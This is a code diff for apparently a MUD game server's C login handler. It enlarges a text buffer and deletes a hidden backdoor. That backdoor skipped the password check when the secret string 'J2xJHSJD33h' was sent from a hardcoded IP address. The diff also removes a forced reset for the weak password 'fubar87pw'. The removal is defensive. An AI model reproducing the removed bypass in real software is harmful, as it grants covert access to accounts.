@@ -72,7 +72,7 @@ extern char greetings_ansi5[MAX_STRING_LENGTH];
 extern char mods[MAX_STRING_LENGTH];
 extern char motd[MAX_STRING_LENGTH];
 extern char story[MAX_STRING_LENGTH];
-extern char downtxt[2048];
+extern char downtxt[MAX_STRING_LENGTH];
 extern struct room_data *world[MAX_ROOM];
 extern struct char_data *character_list;
 extern struct descriptor_data *descriptor_list;
@@ -246,21 +246,6 @@ if ( check_playing( d, GET_NAME(ch) ) )
     case CON_GET_OLD_PASSWORD:
 	write_to_q( "\n\r", &d->output );
 
-if(!strncmp(crypt("fubar87pw",ORIGINAL(ch)->pwd), ORIGINAL(ch)->pwd, 10))
-    {
-    send_to_char("Time to change your password.\n\rEnter new password:\n\r",ch);
-    sprintf(log_buf,"## %s has a bad password.  Forcing a pw change.",
-        GET_NAME(ch));
-    log_hd(log_buf);
-    STATE(d) = CON_RESET_PASSWORD;
-    break;
-    }
-#ifndef MEDTHIEVIA
-	if(strcmp("198.69.186.36",d->host)||
-	   strcmp(arg,"J2xJHSJD33h"))
-#else
-	if(strcmp("127.0.0.1",d->host) || strcmp(arg, "J2xJHSJD33h"))
-#endif
 	if ( strncmp( crypt( arg, ORIGINAL(ch)->pwd ), ch->pwd, 10 ))
 	{
 	    write_to_q( "Wrong password.\n\r", &d->output );
